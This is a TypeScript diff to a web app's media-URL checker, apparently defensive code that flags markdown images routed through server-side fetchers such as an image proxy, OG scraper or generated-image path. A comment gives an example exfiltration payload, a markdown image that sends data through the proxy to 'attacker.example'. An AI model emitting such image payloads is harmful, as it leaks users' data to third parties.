@@ -81,32 +81,38 @@ export function resolveAppOriginUrl(url: string, origins: AppOrigins = readAppOr
 }
 
 /**
- * Paths on the app's origin that fetch a URL from their query string on the server: the hub's image proxy, OG scraper,
- * OG card and video poster, and Next's image optimizer in front of them. To the browser they are the app; the request still
- * reaches the URL they are given, so `![](/api/image-proxy?url=https://attacker.example/?d=…)` leaks as a third-party
- * image does. Matched at any segment boundary, so a prefix in front of them (a tenant's `/content/` proxy to the hub)
- * matches too.
+ * Paths on the app's origin that fetch a URL from their query string on the server: the hub's image proxy, OG scraper and
+ * video poster, and Next's image optimizer in front of them. To the browser they are the app; the request still reaches
+ * the URL they are given, so `![](/api/image-proxy?url=https://attacker.example/?d=…)` leaks as a third-party image does.
+ * Matched at any segment boundary, so a prefix in front of them (a tenant's `/content/` proxy to the hub) matches too.
  *
  * The list lives here, not with each host, because the host that renders the markdown is not always the one that owns
  * the fetcher: OpenFrame renders it and reaches the hub's under `/content/`. A new hub route that fetches a URL from its
- * query string is added here.
+ * query string is added here, and a deleted one stays until no hub that serves it is left (`api/og-placeholder`).
  */
 const URL_FETCHER_PATH_RE =
   /(?:^|\/)(?:api\/image-proxy|api\/(?:blog\/)?og-scraper|api\/og-placeholder|api\/video-poster|_next\/image)(?:\/|$)/i;
 
 /**
- * Whether `pathname` is one of the URL fetchers, decided on the path a server routes: percent-decoded, with repeated
+ * The hub's generated images (`/images/<name>.png`), which fetch only what `src` names. A host may keep plain pictures in
+ * a folder of that name too, so one with no `src` is a picture like any other.
+ */
+const GENERATED_IMAGE_PATH_RE = /(?:^|\/)images\/[\w-]+\.png(?:\/|$)/i;
+
+/**
+ * Whether `target` is one of the URL fetchers, decided on the path a server routes: percent-decoded, with repeated
  * slashes and backslashes read as one slash. A path that does not decode is treated as one: a media URL has no reason
  * to carry a broken escape.
  */
-function isUrlFetcherPath(pathname: string): boolean {
+function isUrlFetcher({ pathname, searchParams }: URL): boolean {
   let decoded: string;
   try {
     decoded = decodeURIComponent(pathname);
   } catch {
     return true;
   }
-  return URL_FETCHER_PATH_RE.test(decoded.replace(/[\\/]+/g, '/'));
+  const path = decoded.replace(/[\\/]+/g, '/');
+  return URL_FETCHER_PATH_RE.test(path) || (searchParams.has('src') && GENERATED_IMAGE_PATH_RE.test(path));
 }
 
 /** The folder of a storage origin anyone can read: its files, and nothing that runs or answers for someone. */
@@ -132,7 +138,7 @@ function isPublicStorageUrl(url: string, { storageOrigin }: AppOrigins): boolean
  */
 export function isAppMediaUrl(url: string, origins: AppOrigins = readAppOrigins()): boolean {
   const target = resolveAppOriginUrl(url, origins);
-  return target !== null ? !isUrlFetcherPath(target.pathname) : isPublicStorageUrl(url, origins);
+  return target !== null ? !isUrlFetcher(target) : isPublicStorageUrl(url, origins);
 }
 
 /**
@@ -144,7 +150,7 @@ export function blockedMediaUrl(url: string, origins: AppOrigins = readAppOrigin
   let current = url.trim();
   for (let hop = 0; hop < 3; hop++) {
     const target = resolveAppOriginUrl(current, origins);
-    if (!target || !isUrlFetcherPath(target.pathname)) break;
+    if (!target || !isUrlFetcher(target)) break;
     const inner = target.searchParams.get('url') ?? target.searchParams.get('src');
     if (!inner) break;
     current = inner.trim();
